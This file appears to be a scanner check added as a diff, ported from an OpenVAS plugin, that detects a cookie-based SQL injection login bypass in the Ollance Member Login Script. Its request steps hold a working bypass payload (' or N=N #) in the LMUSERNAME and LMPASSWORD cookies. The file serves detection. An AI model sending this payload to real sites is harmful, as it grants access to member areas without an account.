@@ -1,0 +1,126 @@
+# Ollance Member Login Script members/index.php cookie SQL injection login bypass (no CVE)
+#
+# members/index.php builds its login query from the LMUSERNAME and LMPASSWORD cookies, so the cookies
+# ' or N=N # open a session without an account and the page shows a Logout link.
+#
+# Detection (QoD 75): login.php must show "Powered by <a" and ">Ollance Member Login Script<". The request of the NVT
+# to members/index.php with both cookies set to "' or N=N #" (random N) must answer 200 with ">Logout<". Control: the
+# same request with the false condition "' or N=N+1 #" must not show ">Logout<", so pages that always show the link
+# are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_ollance_member_login_script_mult_vuln.nasl (GPL-2.0-only). Improvement
+# over the NVT: random operands and false-condition control.
+uid: 05cac3d2-ba02-4a47-a886-b8ab1b111dfd
+name: "Ollance Member Login Script cookie SQL injection login bypass"
+description: |
+  The Ollance Member Login Script puts the LMUSERNAME and LMPASSWORD cookies into the SQL query that checks a
+  session without sanitising them, so an attacker can open the members area without an account.
+
+  This check recognises the script from its login.php page under the web root and /php-member-login, then requests
+  members/index.php with both cookies set to a true condition (' or N=N #) and again with a false one (' or N=N+1 #)
+  for random N. It reports the script when the true condition shows the Logout link and the false one does not.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [ollance, member-login, sqli, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let n = rand_int(1000, 9999);
+      #{ n: n, f: n + 1 }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/php-member-login"]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/login.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(page.body) == "string" { page.body } else { "" };
+      #{ ok: page.status == 200 && stridx(b, "Powered by <a") >= 0 && stridx(b, ">Ollance Member Login Script<") >= 0 }
+    store_as: m
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/members/index.php"
+    headers:
+      Cookie: "LMUSERNAME=%27+or+{{g.n}}%3D{{g.n}}+%23; LMPASSWORD=%27+or+{{g.n}}%3D{{g.n}}+%23"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/members/index.php"
+    headers:
+      Cookie: "LMUSERNAME=%27+or+{{g.n}}%3D{{g.f}}+%23; LMPASSWORD=%27+or+{{g.n}}%3D{{g.f}}+%23"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let ib = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let cb = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && inj.status == 200 && ctl.status > 0 && stridx(ib, ">Logout<") >= 0 && stridx(cb, ">Logout<") < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Ollance Member Login Script cookie SQL injection login bypass"
+        description: "The members area of the Ollance Member Login Script opened with SQL conditions in the LMUSERNAME and LMPASSWORD cookies (the Logout link was shown), while a false condition did not open it."
+        remediation: "Replace the Ollance Member Login Script, which has no vendor fix, or restrict access to members/index.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/members/index.php with the cookies set to ' or {{g.n}}={{g.n}} # showed the Logout link; with ' or {{g.n}}={{g.f}} # it did not"
+      stop: true
